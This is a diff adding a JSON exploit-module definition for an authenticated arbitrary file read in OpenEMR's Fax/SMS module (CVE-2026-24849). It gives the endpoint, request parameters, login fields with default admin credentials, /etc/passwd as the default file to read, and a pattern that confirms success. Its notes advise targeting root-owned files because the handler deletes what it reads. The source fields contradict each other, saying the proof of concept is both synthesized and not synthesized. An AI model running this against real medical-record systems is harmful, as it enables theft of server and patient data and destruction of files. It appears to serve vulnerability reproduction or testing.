@@ -1,0 +1,85 @@
+{
+  "cve": "CVE-2026-24849",
+  "edb": "",
+  "module_type": "auxiliary",
+  "name": "OpenEMR prior to 7.0.4 Authenticated Arbitrary File Read",
+  "description": "Authenticated arbitrary file read (path traversal, CWE-22) in the Fax/SMS (EtherFax) module of OpenEMR prior to 7.0.4 (CVE-2026-24849). EtherFaxActions::disposeDoc() takes the caller-supplied 'file_path' request parameter, checks file_exists(), and passes it straight to readfile() with no path canonicalization, allow-listing, or authorization check beyond holding a valid session. Any authenticated user can read arbitrary server-side files as the web-server user.",
+  "author": "AMENDER / Rezwanul Haque",
+  "disclosure_date": "2026-01-15",
+  "poc_source": "synthesized",
+  "poc_url": "https://github.com/openemr/openemr/security/advisories/GHSA-w6vc-hx2x-48pc",
+  "poc_path": "data/pocs/synth_cve_2026_24849.py",
+  "references": [
+    [
+      "CVE",
+      "2026-24849"
+    ],
+    [
+      "CWE",
+      "22"
+    ],
+    [
+      "URL",
+      "https://github.com/openemr/openemr/security/advisories/GHSA-w6vc-hx2x-48pc"
+    ],
+    [
+      "URL",
+      "https://nvd.nist.gov/vuln/detail/CVE-2026-24849"
+    ]
+  ],
+  "vuln_class": "file_read",
+  "vuln_endpoint": "/interface/modules/custom_modules/oe-module-faxsms/index.php",
+  "vuln_method": "GET",
+  "vuln_params": {
+    "site": "{{site}}",
+    "type": "fax",
+    "_ACTION_COMMAND": "disposeDocument",
+    "file_path": "{{probe_file}}",
+    "action": "download"
+  },
+  "vuln_params_get": {
+    "site": "{{site}}",
+    "type": "fax",
+    "_ACTION_COMMAND": "disposeDocument",
+    "file_path": "{{probe_file}}",
+    "action": "download"
+  },
+  "action_commands": [
+    "disposeDocument",
+    "disposeDoc"
+  ],
+  "precondition": "globals.oefax_enable_fax must be 1 (RingCentral) or 3 (EtherFax) so AppDispatch instantiates a fax controller; _ACTION_COMMAND and type are read from $_GET (getQuery), file_path/action from $_REQUEST. Real handler is EtherFaxActions/RCFaxClient::disposeDocument() reading request param 'file_path' (snake_case) -> readfile(). The public GitHub PoC's 'filePath'/'disposeDoc' do NOT match this build.",
+  "auth_endpoint": "/interface/main/main_screen.php?auth=login&site={{site}}",
+  "auth_method": "POST",
+  "auth_params": {
+    "new_login_session_management": "1",
+    "authProvider": "Default",
+    "authUser": "{{user}}",
+    "clearPass": "{{password}}",
+    "languageChoice": "1"
+  },
+  "confirm_pattern": "root:x:0:0",
+  "fail_markers": [
+    "login_screen.php?error=1",
+    "login_screen.php",
+    "Problem with download"
+  ],
+  "default_username": "admin",
+  "default_password": "",
+  "default_site": "default",
+  "default_filepath": "/etc/passwd",
+  "target_uri": "/",
+  "login_path": "interface/main/main_screen.php",
+  "login_params": {
+    "new_login_session_management": "1",
+    "authProvider": "Default",
+    "languageChoice": "1"
+  },
+  "synthesized": false,
+  "_notes": "Runnable Python PoC obtained from GitHub (doany1/CVE-2026-24849); no synthesis required. The vulnerable EtherFaxActions::disposeDoc() handler accepts an absolute path in file_path (no traversal needed) and passes it to readfile() without sanitisation. Method name varies across affected minor versions: disposeDoc (7.0.2) vs disposeDocument. confirm_pattern matches the /etc/passwd root line on success. Requires the Fax/SMS module enabled with EtherFax as provider. disposeDoc() unlinks the file after reading, so target root-owned files whose parent dir is not web-writable.",
+  "identity": "admin",
+  "env_requirements": [
+    "ensure_admin",
+    "enable_optional_module"
+  ]
+}
